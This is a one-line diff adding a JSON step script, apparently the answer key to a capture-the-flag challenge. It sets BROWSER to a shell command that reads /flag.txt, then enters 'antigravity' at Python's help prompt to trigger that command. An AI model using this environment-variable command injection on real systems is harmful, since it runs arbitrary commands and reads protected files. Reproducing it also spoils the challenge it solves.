@@ -1,0 +1,1 @@
+{"steps":[{"recv_until":"KEY=VALUE: "},{"send_line":"BROWSER=sh -c 'cat /flag.txt' %s","recv_until":"help> "},{"send_line":"antigravity","recv_all":true,"timeout":10}]}
